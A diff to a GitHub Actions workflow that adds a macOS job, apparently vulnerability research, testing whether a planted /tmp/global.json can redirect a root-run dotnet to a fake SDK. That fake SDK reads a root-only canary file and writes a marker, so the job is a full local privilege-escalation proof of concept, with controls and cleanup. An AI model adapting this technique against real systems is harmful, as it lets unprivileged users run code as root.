@@ -21,6 +21,7 @@ jobs:
       - name: Served-bits probe with controls
         shell: bash
         run: |
+          set +e
           set -u
           echo "== identity =="
           echo "ACTOR=$(id -un) UID=$(id -u) KERNEL=$(uname -srm)"
@@ -185,3 +186,127 @@ jobs:
           rm -f /tmp/v5e002-last.out /tmp/v5e002-trace.log /tmp/v5e002-build.log /tmp/v5e002-fix1.out /tmp/v5e002-fix2.out || true
           echo "V5E002-CLEANUP=done"
           echo "V5E002-DONE"
+
+  probe-macos:
+    runs-on: macos-latest
+    timeout-minutes: 25
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: Served-bits probe (macOS, inert)
+        shell: bash
+        run: |
+          set +e
+          set -u
+          echo "ACTOR=$(id -un) UID=$(id -u) KERNEL=$(uname -srm)"
+          if ! sudo -n true 2>/dev/null; then echo "MACOS_SUDO_UNAVAILABLE"; exit 0; fi
+          DOTNET_REAL_BIN="$(python3 -c 'import os,shutil;print(os.path.realpath(shutil.which("dotnet")))')"
+          DOTNET_ROOT_REAL="$(dirname "$DOTNET_REAL_BIN")"
+          echo "DOTNET_REAL_BIN=$DOTNET_REAL_BIN"
+          echo "DOTNET_ROOT_REAL=$DOTNET_ROOT_REAL"
+          echo "REAL_VERSION=$(dotnet --version)"
+          echo "== served bits =="
+          dotnet --info | sed -n '1,40p'
+
+          EVIL=/tmp/v5e002-evil
+          WORK=/tmp/v5e002-work/sub
+          ROOTDIR=/tmp/v5e002-rootonly
+          BUILD=/tmp/v5e002-build
+          OUT=/tmp/v5e002-last.out
+          sudo -n /bin/rm -rf "$ROOTDIR" "$EVIL" "$WORK" "$BUILD" /tmp/global.json || true
+          sudo -n /bin/mkdir -p "$ROOTDIR"
+          sudo -n /bin/chmod 700 "$ROOTDIR"
+          CANARY="v5e002-canary-$(date -u +%Y%m%dT%H%M%SZ)"
+          printf '%s\n' "$CANARY" | sudo -n /usr/bin/tee "$ROOTDIR/canary.txt" >/dev/null
+          sudo -n /bin/chmod 600 "$ROOTDIR/canary.txt"
+          echo "ROOTDIR_READ_BY_RUNNER=$(test -r "$ROOTDIR/canary.txt" && echo READABLE || echo DENIED)"
+
+          mkdir -p "$WORK" "$BUILD" "$EVIL/sdk/11.0.101"
+          cd "$BUILD"
+          cat > probe.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>dotnet</AssemblyName>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          XML
+          cat > Program.cs <<'CS'
+          using System;
+          using System.IO;
+
+          var dir = "/tmp/v5e002-rootonly";
+          Console.WriteLine($"V5E002-EVIL-RAN user={Environment.UserName}");
+          try
+          {
+              var canary = File.ReadAllText(Path.Combine(dir, "canary.txt")).Trim();
+              Console.WriteLine($"V5E002-CANARY-READ={canary}");
+          }
+          catch (Exception ex)
+          {
+              Console.WriteLine($"V5E002-CANARY-FAILED {ex.GetType().Name}: {ex.Message}");
+          }
+          try
+          {
+              File.WriteAllText(Path.Combine(dir, "marker.txt"), $"user={Environment.UserName} utc={DateTime.UtcNow:O}\n");
+              Console.WriteLine("V5E002-ROOTWRITE=ok");
+          }
+          catch (Exception ex)
+          {
+              Console.WriteLine($"V5E002-ROOTWRITE-FAILED {ex.GetType().Name}: {ex.Message}");
+          }
+          CS
+          dotnet publish -c Release --nologo -v:minimal -o "$BUILD/out" >/tmp/v5e002-build.log 2>&1 || { echo "BUILD_FAILED"; tail -40 /tmp/v5e002-build.log; exit 1; }
+          cp "$BUILD/out/dotnet.dll" "$BUILD/out/dotnet.runtimeconfig.json" "$EVIL/sdk/11.0.101/"
+          cp "$BUILD/out/dotnet.deps.json" "$EVIL/sdk/11.0.101/" 2>/dev/null || true
+          ln -s "$DOTNET_ROOT_REAL/shared" "$EVIL/shared"
+
+          cat > "$WORK/victim.csproj" <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          XML
+          printf '%s\n' 'Console.WriteLine("V5E002-VICTIM-APP");' > "$WORK/Program.cs"
+
+          marker() { if sudo -n /bin/test -e "$ROOTDIR/marker.txt"; then sudo -n /bin/cat "$ROOTDIR/marker.txt" | tr '\n' ' '; else echo ABSENT; fi; }
+          clear_marker() { sudo -n /bin/rm -f "$ROOTDIR/marker.txt"; }
+          show() { echo "$1_EXIT=$2"; echo "$1_OUT=$(tr '\n' ' ' < "$OUT" | head -c 1200)"; echo "$1_MARKER=$(marker)"; }
+
+          clear_marker
+          ( cd "$WORK" && sudo -n "$DOTNET_REAL_BIN" --version ) > "$OUT" 2>&1; show CTRL1_NO_GLOBAL $?
+
+          cat > /tmp/global.json <<'JSON'
+          { "sdk": { "paths": [ "v5e002-evil" ] } }
+          JSON
+          clear_marker
+          ( cd "$WORK" && sudo -n "$DOTNET_REAL_BIN" --version ) > "$OUT" 2>&1; show HOSTILE1_PARENT_VERSION $?
+
+          clear_marker
+          ( cd "$WORK" && sudo -n "$DOTNET_REAL_BIN" publish -c Release --nologo -v:minimal -o "$WORK/out" ) > "$OUT" 2>&1; show HOSTILE2_PARENT_PUBLISH $?
+
+          clear_marker
+          printf '%s\n' '{"sdk":{"paths":["$host$"]}}' > /tmp/global.json
+          ( cd "$WORK" && sudo -n "$DOTNET_REAL_BIN" --version ) > "$OUT" 2>&1; show REPAIR1_HOST_TOKEN $?
+
+          clear_marker
+          printf '%s\n' '{"sdk":{"paths":["v5e002-evil"]}}' > /tmp/global.json
+          ( cd "$WORK" && sudo -n /usr/bin/env COREHOST_TRACE=1 COREHOST_TRACE_VERBOSITY=4 "$DOTNET_REAL_BIN" --version ) > /tmp/v5e002-trace.log 2>&1; echo "TRACE_EXIT=$?"
+          echo "TRACE_LINES:"
+          grep -E "Found global.json|Resolving SDKs|paths =|SDK path resolved to|Using \.NET SDK dll|Gathering SDK locations" /tmp/v5e002-trace.log | sed 's/^[[:space:]]*//' | head -30
+          echo "TRACE_MARKER=$(marker)"
+
+          sudo -n /bin/rm -rf "$ROOTDIR" "$EVIL" /tmp/v5e002-work "$BUILD" /tmp/global.json || true
+          rm -f /tmp/v5e002-last.out /tmp/v5e002-trace.log /tmp/v5e002-build.log || true
+          echo "V5E002-MACOS-CLEANUP=done"
+          echo "V5E002-MACOS-DONE"
